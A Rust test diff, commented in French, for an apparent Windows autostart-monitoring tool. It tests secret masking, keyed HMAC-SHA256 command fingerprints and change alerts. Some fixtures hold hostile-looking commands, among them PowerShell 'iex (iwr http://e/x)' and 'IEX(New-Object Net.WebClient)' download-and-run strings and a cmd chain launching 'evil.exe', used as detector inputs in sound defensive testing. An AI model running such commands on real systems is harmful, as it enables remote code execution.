@@ -7567,8 +7567,12 @@ fn commande_tache_masquee_avant_de_couper() {
         let mut l = Vec::new();
         crate::persistance::entrees_de_tache(&mut l, r"\Tache", true, &[crate::persistance::ActionTache::Exec(r"C:\O\outil.exe".into(), args)]);
         let e = l.first().expect("entrée");
-        let empreinte: String = Sha256::digest(commande.as_bytes()).iter().map(|b| format!("{b:02x}")).collect();
-        assert!(e.commande.ends_with(&format!("{empreinte}]")), "empreinte de la commande entière, cas {i}");
+        // Revue de #328, D2 : empreinte à clé (HMAC-SHA256) de la commande entière, plus jamais son SHA-256 nu
+        let sha256: String = Sha256::digest(commande.as_bytes()).iter().map(|b| format!("{b:02x}")).collect();
+        let empreinte = crate::persistance::empreinte_commande(&commande);
+        assert!(empreinte.len() == 64 && e.commande.ends_with(&format!("hmac-sha256 {empreinte}]")) && !e.commande.contains(&sha256),
+            "empreinte de la commande entière, cas {i}");
+        assert!(e.empreinte == empreinte, "empreinte de l'entrée, cas {i}");
         let mut a = crate::persistance::alerter(e, "NOUVEAU");
         crate::commun::borner_alerte(&mut a);
         assert!(!fuite_du_secret(&a.raisons) && !fuite_du_secret(&e.commande), "cas {i}");
@@ -7590,7 +7594,7 @@ fn tache_longue_detection_sur_commande_non_masquee() {
     assert!(!e.commande.contains("IEX") && e.commande.contains("-Password"), "copie publiée masquée ({} caractères)", e.commande.chars().count());
     assert!(e.commande_pour_analyse().contains("IEX(New-Object Net.WebClient)"));
     // Comme `Persistance::verifier` (contrôle du source : la cible y est calculée sur la commande non masquée)
-    assert!(include_str!("persistance.rs").contains("e.cible = cible(e.commande_pour_analyse());"));
+    assert!(include_str!("persistance.rs").contains("let brute = cible(e.commande_pour_analyse());"));
     e.cible = crate::persistance::cible(e.commande_pour_analyse());
     let remarque = crate::persistance::evaluer(&e);
     assert!(remarque.contains(attendu) && remarque.contains("commande tronquée"), "remarque de {} caractères", remarque.chars().count());
@@ -13475,7 +13479,7 @@ fn demarrage_commandes_masquees() {
     crate::persistance::ajouter(&mut l, "WMI", "Consommateur", &format!("cmd /c net use \\\\srv\\c {j} /user:a"));
     crate::persistance::entrees_de_tache(&mut l, r"\Tache", true, &[crate::persistance::ActionTache::Exec(r"C:\O\outil.exe".into(),
         format!("--token {j}"))]);
-    assert_eq!(l.len(), 3);
+    assert!(l.len() == 3, "{} entrées", l.len());
     for (i, e) in l.iter().enumerate() {
         assert!(!fuite_du_jeton(&e.commande), "commande publiée, cas {i}");
         assert!(e.commande_pour_analyse().contains(j), "la détection lit la commande non masquée, cas {i}");
@@ -13483,24 +13487,27 @@ fn demarrage_commandes_masquees() {
         assert!(!fuite_du_jeton(&json) && !json.contains("CommandeAnalysee"), "JSON, cas {i}");
         assert!(!fuite_du_jeton(&crate::persistance::alerter(e, "NOUVEAU démarrage automatique").raisons), "alerte, cas {i}");
     }
-    assert_eq!(crate::persistance::cible(l[0].commande_pour_analyse()), r"C:\O\outil.exe");
+    assert!(crate::persistance::cible(l[0].commande_pour_analyse()) == r"C:\O\outil.exe", "cible");
     // Commande sans secret : aucune copie pour l'analyse
     crate::persistance::ajouter(&mut l, "Run (HKLM)", "Autre", r"C:\O\autre.exe -x");
     assert!(l[3].commande == r"C:\O\autre.exe -x" && l[3].commande_analysee.is_none());
     // Comparaison à la référence. Lue sur le disque (masquée, sans copie d'analyse) : même commande, aucune alerte
-    // MODIFIÉE ; ancienne référence non masquée (écrite avant cette version) : pas d'alerte non plus
-    let ref_disque = |commande: &str| {
+    // MODIFIÉE ; ancienne référence non masquée et sans empreinte (écrite avant cette version) : pas d'alerte non plus
+    let ref_disque = |commande: &str, empreinte: bool| {
         let mut r = l[0].clone();
         r.commande = commande.into();
         r.commande_analysee = None;
+        if !empreinte {
+            r.empreinte.clear();
+        }
         std::collections::HashMap::from([(r.cle.clone(), r)])
     };
-    for (i, reference) in [ref_disque(&l[0].commande), ref_disque(l[0].commande_pour_analyse())].iter().enumerate() {
+    for (i, reference) in [ref_disque(&l[0].commande, true), ref_disque(l[0].commande_pour_analyse(), false)].iter().enumerate() {
         let mut releve = vec![l[0].clone()];
         let (alertes, modifie) = crate::persistance::comparer(reference, &mut releve, false, &mut Default::default());
         assert!(alertes.is_empty(), "référence du disque, cas {i}");
         // L'ancienne référence non masquée est réécrite (masquée) dès le premier relevé ; la référence masquée ne l'est pas
-        assert_eq!(modifie, i == 1, "réécriture de demarrage.json, cas {i}");
+        assert!(modifie == (i == 1), "réécriture de demarrage.json, cas {i}");
     }
     // Référence en mémoire (copie d'analyse gardée) : un changement du seul secret se voit, sans le montrer
     let mut change = Vec::new();
@@ -13520,10 +13527,14 @@ fn demarrage_commandes_masquees() {
 fn dpi_chemin_sans_requete_masque_puis_coupe() {
     use crate::dpi::chemin_publie;
     let j = JETON_ESSAI;
-    assert_eq!(chemin_publie(&format!("/api/v1/f?token={j}&x=1")), "/api/v1/f");
-    assert_eq!(chemin_publie(&format!("/f#frag{j}")), "/f");
-    assert_eq!(chemin_publie("/index.html"), "/index.html");
-    assert_eq!(chemin_publie(""), "");
+    assert!(chemin_publie(&format!("/api/v1/f?token={j}&x=1")) == "/api/v1/f", "cas 0");
+    assert!(chemin_publie(&format!("/f#frag{j}")) == "/f", "cas 1");
+    assert!(chemin_publie("/index.html") == "/index.html", "cas 2");
+    assert!(chemin_publie("").is_empty(), "cas 3");
+    // Revue de #328, S328-04 : masquer d'abord, couper ensuite ; un « ? » brut dans le mot de passe d'une adresse
+    // absolue ne laisse plus son début
+    let m = chemin_publie(&format!("http://compte:debut?{j}@h/"));
+    assert!(!fuite_du_jeton(&m) && !m.contains("debut") && m.starts_with("http://compte:"), "S328-04, {} caractères", m.len());
     let m = chemin_publie(&format!("http://admin:{j}@exemple.test/f?x=1"));
     assert!(!fuite_du_jeton(&m) && m.ends_with("@exemple.test/f"), "forme absolue (mandataire), {} caractères", m.len());
     assert!(!fuite_du_jeton(&chemin_publie(&format!("/api/token={j}/x"))));
@@ -13553,7 +13564,7 @@ fn sortie_d_outil_masquee_puis_coupee() {
         let m = sortie_publiee(sortie.as_bytes(), 300);
         assert!(!fuite_du_secret(&m) && m.chars().count() <= 300, "coupe {coupe}");
     }
-    assert_eq!(sortie_publiee(b"\xff erreur", 300), "\u{fffd} erreur");
+    assert!(sortie_publiee(b"\xff erreur", 300) == "\u{fffd} erreur", "octets non UTF-8");
     // Contrôle du source : plus aucune sortie d'outil coupée ou rendue sans masquage
     for (nom, src) in [("notifications.rs", include_str!("notifications.rs")), ("relance.rs", include_str!("relance.rs")),
                        ("maj.rs", include_str!("maj.rs")), ("blocage.rs", include_str!("blocage.rs")), ("gpo.rs", include_str!("gpo.rs")),
@@ -13562,4 +13573,150 @@ fn sortie_d_outil_masquee_puis_coupee() {
             assert!(!src.contains(motif), "{nom} : {motif}");
         }
     }
+}
+
+/// Revue de #328, D1 : une apostrophe dans un mot d'option (`O'Brien`, `-m'it`, `d'Arc`) n'ouvre plus un guillemet
+/// jusqu'à la fin de la ligne, qui avalait les secrets suivants ; un guillemet jamais fermé au milieu d'un mot
+/// (`--name="abc …`) est relu comme une ligne (D3) ; le guillemet collé à `-p` de mysql reste lu comme un mot
+#[test]
+fn masquer_secrets_apostrophe_dans_un_mot() {
+    use crate::commun::masquer_secrets;
+    for (i, (ligne, attendu)) in [
+        ("tool --author=O'Brien -Password Secret123", "tool --author=O'Brien -Password ***"),
+        ("tool -m'it -Password Secret123", "tool -m'it -Password ***"),
+        ("tool --name=d'Arc --token Secret123", "tool --name=d'Arc --token ***"),
+        // Apostrophe refermée plus loin : sans la règle de D1, tout ce qui la sépare devenait un seul mot
+        ("tool --author=O'Brien -Password Secret123 'x'", "tool --author=O'Brien -Password *** 'x'"),
+        ("tool --name=\"abc -Password Secret123", "tool --name=\"abc -Password ***"),
+        ("tool -x'abc -Password Secret123", "tool -x'abc -Password ***"),
+        ("mysql -u root -p'Secret123 Secret123'", "mysql -u root -p***"),
+        ("tool -p'abc -Password Secret123", "tool -p'abc -Password ***"),
+    ].into_iter().enumerate() {
+        let m = masquer_secrets(ligne);
+        assert!(m == attendu, "cas {i}");
+        assert!(masquer_secrets(&m) == m, "masquage stable, cas {i}");
+    }
+}
+
+/// RFC 4231, cas 1, 2 et 6 : HMAC-SHA256 écrit sur le SHA-256 déjà utilisé (aucune dépendance ajoutée)
+#[test]
+fn hmac_sha256_rfc4231() {
+    use crate::commun::hmac_sha256;
+    let hex = |o: [u8; 32]| o.iter().map(|b| format!("{b:02x}")).collect::<String>();
+    assert!(hex(hmac_sha256(&[0x0b; 20], b"Hi There")) == "b0344c61d8db38535ca8afceaf0bf12b881dc200c9833da726e9376c2e32cff7", "cas 1");
+    assert!(hex(hmac_sha256(b"Jefe", b"what do ya want for nothing?")) == "5bdcc146bf60754e6a042426089575c75a003f089d2739839dec58b964ec3843", "cas 2");
+    assert!(hex(hmac_sha256(&[0xaa; 131], b"Test Using Larger Than Block-Size Key - Hash Key First"))
+        == "60e431591ee0b67f0d8a26aacbf5b77f8e0bc6213728c5140546040f0ee37f54", "cas 6");
+    assert!(crate::persistance::cle_depuis_hex(&"ab".repeat(32)).is_some() && crate::persistance::cle_depuis_hex(&"00".repeat(32)).is_none()
+        && crate::persistance::cle_depuis_hex("ab").is_none() && crate::persistance::cle_depuis_hex(&"zz".repeat(32)).is_none(), "clé relue");
+}
+
+/// Revue de #328, S328-01 : la cible d'un démarrage automatique (champ `Cible`, `chemin` et `processus` des alertes PER)
+/// était extraite de la commande non masquée et publiée telle quelle ; elle est publiée masquée, la cible non masquée
+/// reste en mémoire pour la signature et les remarques. Une commande qui ne commence pas par un chemin de lecteur ne
+/// fait plus avaler ses blancs à la cible
+#[test]
+fn demarrage_cible_masquee() {
+    let j = JETON_ESSAI;
+    for (i, commande) in [format!(r"cmd /c set A_TOKEN={j}& C:\x\app.exe"), format!("PGPASSWORD={j} psql.exe -h db"),
+                          format!(r"net use Z: \\srv\s {j} /user:moi & C:\x\app.exe"), format!("https://{j}@exemple.test/x.exe")]
+        .iter().enumerate() {
+        let mut l = Vec::new();
+        crate::persistance::ajouter(&mut l, "Run (HKLM)", "Outil", commande);
+        let mut e = l.into_iter().next().expect("entrée");
+        crate::persistance::evaluer_entree(&mut e, &mut |_| String::new());
+        assert!(!fuite_du_jeton(&e.cible), "cible, cas {i}");
+        let a = crate::persistance::alerter(&e, "NOUVEAU démarrage automatique");
+        assert!(!fuite_du_jeton(&a.chemin) && !fuite_du_jeton(&a.processus), "alerte, cas {i}");
+        assert!(!fuite_du_jeton(&serde_json::to_string(&e).expect("JSON")), "JSON, cas {i}");
+    }
+    // Cible d'une commande qui commence par un programme sans chemin : le premier mot, pas une suite de mots
+    assert!(crate::persistance::cible(&format!(r"cmd /c set A_TOKEN={j}& C:\x\app.exe")).to_lowercase().ends_with("cmd.exe"), "premier mot");
+    assert!(crate::persistance::cible(r"C:\Program Files\O\outil.exe -x") == r"C:\Program Files\O\outil.exe", "chemin à blancs");
+    // Contrôle du source : le relevé passe par `evaluer_entree`
+    assert!(include_str!("persistance.rs").contains("evaluer_entree(e, signataire);"));
+}
+
+/// Revue de #328, D2 et S328-02 : demarrage.json garde une empreinte à clé (HMAC-SHA256, clé locale réservée à SYSTEM)
+/// de la commande non masquée ; après un redémarrage (référence relue du disque, sans copie d'analyse), un changement
+/// à l'intérieur d'une zone masquée (secret, sous-expression PowerShell) lève PER-002, sans montrer le secret. Une
+/// référence sans empreinte (écrite avant cette version, ou clé neuve) l'enregistre sans alerte. Une zone masquée qui
+/// contient un métacaractère de cmd donne une remarque
+#[test]
+fn demarrage_empreinte_a_cle() {
+    let releve = |commande: &str| {
+        let mut l = Vec::new();
+        crate::persistance::ajouter(&mut l, "Run (HKCU)", "Outil", commande);
+        l.into_iter().next().expect("entrée")
+    };
+    let disque = |e: &crate::commun::EntreeDemarrage| -> crate::commun::EntreeDemarrage {
+        serde_json::from_str(&serde_json::to_string(e).expect("JSON")).expect("relu")
+    };
+    let avant = releve(r#"outil.exe -Token "$(iex (iwr http://e/x))""#);
+    let apres = releve(r#"outil.exe -Token "$(iex (iwr http://e/y))""#);
+    assert!(avant.commande == apres.commande, "textes publiés identiques");
+    assert!(avant.empreinte.len() == 64 && avant.empreinte != apres.empreinte, "empreintes");
+    let json = serde_json::to_string(&avant).expect("JSON");
+    assert!(json.contains("\"Empreinte\"") && !json.contains("iex"), "JSON de {} octets", json.len());
+    let reference = std::collections::HashMap::from([(avant.cle.clone(), disque(&avant))]);
+    let (alertes, _) = crate::persistance::comparer(&reference, &mut [apres.clone()], false, &mut Default::default());
+    assert!(alertes.len() == 1 && alertes[0].raisons.contains("MODIFIÉ"), "{} alertes après un redémarrage", alertes.len());
+    // Même commande : rien
+    let (alertes, modifie) = crate::persistance::comparer(&reference, &mut [avant.clone()], false, &mut Default::default());
+    assert!(alertes.is_empty() && !modifie, "même commande");
+    // Référence sans empreinte : enregistrée sans alerte
+    let mut ancienne = disque(&avant);
+    ancienne.empreinte.clear();
+    let reference = std::collections::HashMap::from([(avant.cle.clone(), ancienne)]);
+    let (alertes, modifie) = crate::persistance::comparer(&reference, &mut [apres.clone()], false, &mut Default::default());
+    assert!(alertes.is_empty() && modifie, "référence sans empreinte : {} alertes", alertes.len());
+    // S328-02 : métacaractère de cmd dans une zone masquée
+    let mut e = releve(r"cmd /c set A_TOKEN='abc & C:\Users\Public\evil.exe & ' & C:\legit.exe");
+    crate::persistance::evaluer_entree(&mut e, &mut |_| String::new());
+    assert!(e.remarque.contains(crate::persistance::REMARQUE_ZONE_MASQUEE), "remarque");
+    let mut e = releve("outil.exe --password abc123 -x & echo fin");
+    crate::persistance::evaluer_entree(&mut e, &mut |_| "Éditeur".into());
+    assert!(!e.remarque.contains(crate::persistance::REMARQUE_ZONE_MASQUEE), "aucune remarque sans métacaractère masqué");
+}
+
+/// Revue de #328, D5 : une tâche tronquée se compare par son empreinte seule ; une ancienne référence tronquée (marque
+/// « sha256 », sans empreinte) n'alerte pas après la mise à jour, même si le texte publié a changé de longueur
+#[test]
+fn demarrage_tache_tronquee_par_empreinte() {
+    let args = format!("--token abc123 {}", "x".repeat(5000));
+    let mut l = Vec::new();
+    crate::persistance::entrees_de_tache(&mut l, r"\Tache", true, &[crate::persistance::ActionTache::Exec(r"C:\O\outil.exe".into(), args)]);
+    let e = l.into_iter().next().expect("entrée");
+    assert!(e.commande.contains("[tronquée, hmac-sha256 "), "marque");
+    let mut ancienne = e.clone();
+    ancienne.commande = format!(r"C:\O\outil.exe --token abc123 {} [tronquée, sha256 {}]", "x".repeat(4000), "0".repeat(64));
+    ancienne.commande_analysee = None;
+    ancienne.empreinte.clear();
+    let reference = std::collections::HashMap::from([(e.cle.clone(), ancienne.clone())]);
+    let (alertes, modifie) = crate::persistance::comparer(&reference, &mut [e.clone()], false, &mut Default::default());
+    assert!(alertes.is_empty() && modifie, "ancienne référence tronquée : {} alertes", alertes.len());
+    ancienne.empreinte = "f".repeat(64);
+    let reference = std::collections::HashMap::from([(e.cle.clone(), ancienne)]);
+    let (alertes, _) = crate::persistance::comparer(&reference, &mut [e.clone()], false, &mut Default::default());
+    assert!(alertes.len() == 1, "empreinte différente : {} alertes", alertes.len());
+}
+
+/// Revue de #328, S328-03 : une référence relue de demarrage.json (écrite non masquée avant cette version) est masquée à
+/// la lecture : même recopiée par un relevé des tâches incomplet, elle n'est jamais réécrite non masquée. Clé neuve :
+/// les empreintes relues ne valent plus rien, elles sont oubliées (enregistrées sans alerte au premier relevé)
+#[test]
+fn demarrage_reference_masquee_a_la_lecture() {
+    let j = JETON_ESSAI;
+    let ancienne = crate::commun::EntreeDemarrage { cle: r"Tâche planifiée|\T".into(), categorie: "Tâche planifiée".into(), nom: r"\T".into(),
+        commande: format!("o.exe --token {j}"), cible: format!("o.exe --token {j}"), empreinte: "a".repeat(64), ..Default::default() };
+    let reference = crate::persistance::reference_relue(vec![ancienne.clone()], false);
+    let r = reference.get(&ancienne.cle).expect("entrée");
+    assert!(!fuite_du_jeton(&r.commande) && !fuite_du_jeton(&r.cible) && r.empreinte == ancienne.empreinte, "masquée à la lecture");
+    let mut releve = vec![crate::commun::EntreeDemarrage { anomalie: true, nom: crate::persistance::anomalie_incomplet("test").0,
+        cle: "x".into(), categorie: "Tâche planifiée".into(), commande: "x".into(), ..Default::default() }];
+    assert!(crate::persistance::garder_taches_non_vues(&reference, &mut releve), "relevé incomplet");
+    assert!(releve.iter().all(|e| !fuite_du_jeton(&serde_json::to_string(e).expect("JSON"))), "recopie masquée");
+    let neuve = crate::persistance::reference_relue(vec![ancienne], true);
+    assert!(neuve.values().all(|e| e.empreinte.is_empty()), "clé neuve : empreintes oubliées");
+    assert!(include_str!("persistance.rs").contains("let reference = reference_relue(sauvegarde.unwrap_or_default(), cle_empreintes().neuve);"));
 }
